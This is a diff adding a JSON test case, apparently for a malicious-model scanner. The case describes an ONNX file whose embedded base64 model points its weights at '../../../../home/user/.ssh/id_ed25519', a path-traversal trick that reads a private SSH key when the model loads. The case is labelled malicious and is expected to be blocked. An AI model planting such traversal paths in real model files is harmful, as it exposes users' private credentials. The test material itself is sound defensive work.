@@ -1,0 +1,26 @@
+{
+  "id": "onnx-weights-outside-folder",
+  "title": "ONNX model that keeps its weights in a private file",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "model",
+  "technique": "The model names a file outside its own folder as the place of its weights. A runtime that follows it reads that file, and the content comes back out of the model as numbers.",
+  "trigger": "loading the model",
+  "incident": "Path traversal in ONNX external data",
+  "sources": [
+    "https://nvd.nist.gov/vuln/detail/CVE-2024-27318"
+  ],
+  "files": {
+    "README.md": "# tidy\n\nAn identity model for tests.\n"
+  },
+  "notes": "The file was built by hand and holds one tensor of 16 bytes; the path leads to a file that exists on no test machine.",
+  "generated": [
+    {
+      "generator": "b64",
+      "path": "model.onnx",
+      "params": {
+        "data": "CAgSBHRpZHk6fAodCgZ3ZWlnaHQSA291dBoEc2FtZSIISWRlbnRpdHkSClBBSC1DQU5BUlkqTwgEEAFCBndlaWdodGoxCghsb2NhdGlvbhIlLi4vLi4vLi4vLi4vaG9tZS91c2VyLy5zc2gvaWRfZWQyNTUxOWoMCgZsZW5ndGgSAjE2cAE="
+      }
+    }
+  ]
+}
